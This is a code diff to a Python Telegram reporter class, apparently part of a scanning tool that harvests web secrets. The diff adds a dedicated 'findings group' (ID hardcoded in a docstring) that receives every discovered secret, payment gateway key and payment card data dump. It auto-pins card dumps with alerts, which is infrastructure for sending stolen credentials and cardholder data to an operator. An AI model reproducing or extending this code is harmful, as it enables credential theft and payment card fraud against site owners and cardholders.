@@ -233,7 +233,8 @@ class TelegramReporter:
 
     def __init__(self, bot_token: str, chat_id: str, 
                  rate_limit: float = 1.0, batch_size: int = 5,
-                 discord_webhook: str = "", slack_webhook: str = ""):
+                 discord_webhook: str = "", slack_webhook: str = "",
+                 findings_group_id: str = ""):
         """Initialize the reporter.
         
         Args:
@@ -243,9 +244,11 @@ class TelegramReporter:
             batch_size: Messages to batch before sending
             discord_webhook: Discord webhook URL (v7.0 F.4)
             slack_webhook: Slack webhook URL (v7.0 F.4)
+            findings_group_id: Dedicated group for ALL secrets/cards/findings
         """
         self.bot_token = bot_token
         self.chat_id = chat_id
+        self.findings_group_id = findings_group_id or ""
         self.rate_limit = rate_limit
         self.batch_size = batch_size
         self.stats = ReporterStats()
@@ -404,6 +407,47 @@ class TelegramReporter:
         except Exception as e:
             logger.debug(f"Failed to pin message: {e}")
         return False
+
+    async def _send_to_findings_group(self, text: str):
+        """Send a finding to the dedicated secrets/findings group (-1003720958643).
+        Returns the Message object (for pinning) or None."""
+        if not self.findings_group_id:
+            return None
+        try:
+            now = asyncio.get_running_loop().time()
+            elapsed = now - self._last_send
+            if elapsed < self.rate_limit:
+                await asyncio.sleep(self.rate_limit - elapsed)
+            msg = None
+            if HAS_TELEGRAM and self.bot:
+                # Split long messages
+                chunks = [text[i:i+4096] for i in range(0, len(text), 4096)] if len(text) > 4096 else [text]
+                for chunk in chunks:
+                    msg = await self.bot.send_message(
+                        chat_id=int(self.findings_group_id),
+                        text=chunk,
+                        parse_mode="HTML",
+                        disable_web_page_preview=True,
+                    )
+                self._last_send = asyncio.get_running_loop().time()
+            return msg
+        except Exception as e:
+            logger.debug(f"[Reporter] findings_group send failed: {e}")
+            return None
+
+    async def _pin_in_findings_group(self, msg):
+        """Pin a message in the findings group. Bot needs Pin Messages permission."""
+        if not msg or not self.findings_group_id:
+            return
+        try:
+            if HAS_TELEGRAM and self.bot and hasattr(msg, 'message_id'):
+                await self.bot.pin_chat_message(
+                    chat_id=int(self.findings_group_id),
+                    message_id=msg.message_id,
+                    disable_notification=False,  # ring the bell — cards are critical
+                )
+        except Exception as e:
+            logger.debug(f"[Reporter] Could not pin in findings group: {e}")
 
     # Alias for backwards compat — callers that checked bool(result) still work
     # since Message objects are truthy and None is falsy
@@ -695,6 +739,7 @@ class TelegramReporter:
             message: Pre-formatted HTML message to send
         """
         await self._send_long_message(message)
+        await self._send_to_findings_group(message)
 
     async def report_gateway(self, url: str, key_type: str, key_value: str,
                              extra: Dict = None):
@@ -739,6 +784,7 @@ class TelegramReporter:
         text += f"\n#{key_type.replace('_', '')} #gateway #{self.stats.gateways_found}"
         
         await self._send_message(text)
+        await self._send_to_findings_group(text)
         self._log_finding("gateway", url, _sev_label, _sev_score,
                           {"type": key_type, "secret": _is_secret})
 
@@ -835,14 +881,17 @@ class TelegramReporter:
         text += f"\n#carddata #dump #{self.stats.card_data_found}"
         
         _card_msg = await self._send_long_message(text)
-        # Auto-pin card finds so they don't get buried in the group
+        # Also send to and pin in findings group
+        _fg_msg = await self._send_to_findings_group(text)
+        await self._pin_in_findings_group(_fg_msg)
+        # Auto-pin in main chat too
         if _card_msg and hasattr(_card_msg, 'message_id'):
             try:
                 if HAS_TELEGRAM and self.bot:
                     await self.bot.pin_chat_message(
                         chat_id=self.chat_id,
                         message_id=_card_msg.message_id,
-                        disable_notification=False,  # ring the bell — cards are critical
+                        disable_notification=False,
                     )
             except Exception as _pin_err:
                 logger.debug(f"[Reporter] Could not pin card message: {_pin_err}")
@@ -1068,6 +1117,7 @@ class TelegramReporter:
         )
         
         await self._send_message(text)
+        await self._send_to_findings_group(text)
         self._log_finding("secret", url, _sev_label, _sev_score,
                           {"type": secret_type, "category": category})
 
